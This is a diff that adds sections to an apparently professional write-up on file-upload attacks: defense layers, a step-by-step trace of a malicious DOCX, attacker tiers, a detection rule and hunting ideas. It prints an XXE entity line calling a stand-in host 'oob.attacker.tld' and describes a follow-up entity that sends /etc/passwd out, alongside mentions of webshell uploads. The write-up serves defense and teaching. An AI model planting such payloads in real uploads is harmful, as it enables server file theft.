@@ -68,8 +68,43 @@ A successful upload exploit leaves a chain of artifacts because the file has to 
 
 One honest confession about where the repeat money is: the upload finding I have hit most often across engagements is not a clever bypass at all -- it is an application that validates the extension correctly and then serves the stored file from the same origin with the client-declared content type. Everything needed for stored XSS was granted by one response header, in an app whose upload validation was genuinely good. The lesson repeats: the vulnerability is never at the form; it is at the next place the bytes are trusted.
 
+## The dialectic: steel-manning the upload defense
+
+The best version of this defensethis defense deserves stating better than any vendor states it. A mature stack does all of the following at once: allow-list extension and MIME checks, magic-byte verification, server-generated names, server-fixed content types, `Content-Disposition: attachment` everywhere, uploads on a dedicated origin with no application cookies, a parser fleet with external entities disabled, egress-deny on the processing network, and content scanning at rest. Call it the inert-bytes design: the uploaded file is never interpreted as anything dangerous anywhere in the estate. Against it the classic classes die honestly: no execution origin, no DTD resolution. The bypass evolution that actually happened moved the attack to the remaining interpreters: on one engagement the defense neutered serving, so the payload targeted the thumbnail renderer, whose library carried a known memory-corruption bug; where the renderer was patched, the attack moved to metadata consumers -- EXIF readers, mail-gateway previews, DLP engines. Where does it genuinely hold? Against everything an unresourced actor can bring, completely: serving neutered and parsers patched, the remaining work is 0-day-quality parser exploitation, a different cost tier. What it does not close is the operational door -- files still flow to humans and machines that the design assumes honor it, and the engagement record says that assumption breaks about once per estate.
+
+## End-to-end trace: one DOCX, one DTD, ten hops
+
+Follow a single artifact: a 14 KB resume.docx carrying one injected line in word/document.xml -- `<!DOCTYPE foo [<!ENTITY % x SYSTEM "http://oob.attacker.tld/a">] %%x;>`. Hop 1: the browser POSTs multipart/form-data to /api/v1/uploads. Hop 2: the WAF checks filename and extension, both clean, and passes. Hop 3: application validation reads the multipart content-type (a Word MIME value, attacker-declared but also the true one) and the ZIP magic bytes; both pass, aimed at the wrong layer -- the payload sits in the XML one decompression away. Hop 4: object written to /srv/uploads/tmp/ under a random name, status 202. Hop 5: a background worker dequeues the parse-resume job. Hop 6: the worker unzips to /tmp/extract-9f2/. Hop 7: the worker's XML parser (libxml2, entity resolution still enabled) expands the parameter entity, does a DNS lookup then HTTP GET to oob.attacker.tld -- the moment the attack succeeds, logged nowhere in the application. Hop 8: a second-stage entity wrapping file:///etc/passwd carries the file contents inside the outbound request. Hop 9: parsing completes or fails cosmetically; the worker reports "profile parsed." Hop 10: the attacker reads the callback log. The defense must live at hop 7: egress deny or entity-disabled parsing; hops 2 through 4 were honest and blind.
+
+## Actor tiers on the same upload endpoint
+
+Script kiddie: a public webshell uploader fired across extension variants -- ten POSTs, .php, .php5, .phtml, all logged, all alerting; defenders see a burst of rejected uploads from one session. Organized intrusion set: one DOCX carrying an XXE tuned to the discovered parser fleet, uploaded once from a believable residential session, callback over DNS only; defenders see nothing at upload time, maybe one odd outbound DNS name from a processing subnet. Advanced/resourced actor: does not upload an attack at all. They upload a benign file and attack the handoff -- a filename collision overwriting another tenant's object, a resumable protocol abused to leave a scanner-invisible partial state -- or they wait and bring the parser 0-day only when the target is worth it. Defenders see the absence of signal: a normal upload, a normal parse, and eleven months later an incident whose root-cause file was uploaded on a quiet Tuesday.
+
+## Detection engineering: serving-layer content-type drift
+
+```yaml
+title: Stored Object Served With Scriptable Content Type
+id: 7c3f1a92-4d0e-41b7-9a2f-8c1e6d5b3a07
+status: experimental
+logsource:
+    category: webserver
+detection:
+    selection_serve:
+        cs-method: GET
+        sc-content-type|contains: ['text/html', 'image/svg+xml']
+        cs-uri-stem|contains: '/uploads/'
+    condition: selection_serve
+```
+
+False-positive budget: users occasionally store HTML-ish files in generic buckets -- documentation, test artifacts. In a mid-size estate I measured 3-6 hits a week, all explainable; I accept that because the miss cost is stored XSS in origin. The budget is only honest if the condition gets fixed too.
+
+## What I would hunt next
+
+Three adjacent surfaces this topic implies. Resumable upload protocols (tus, S3 multipart): a file that exists in parts exists in no scanner's model, and the assembly step is a trust handoff of its own. "Import from URL" features: SSRF wearing an upload's clothes, inheriting none of the upload defenses. And the consumers: inventory every service that reads stored files -- thumbnailers, DLP, SIEM attachment preview, backup indexing -- and treat each as a serving layer with its own disposition decision. The forgotten consumer is where the next finding lives.
+
 Never ask "is this upload safe" -- ask where the bytes will be interpreted, by whom, and with what origin.
 
 ---
+
 
 **Hasan Adibara** -- Pentest Team Lead (MTN Irancell), Red Team Operations, Web & Network Penetration Testing. PTES / OWASP / MITRE ATT&CK.
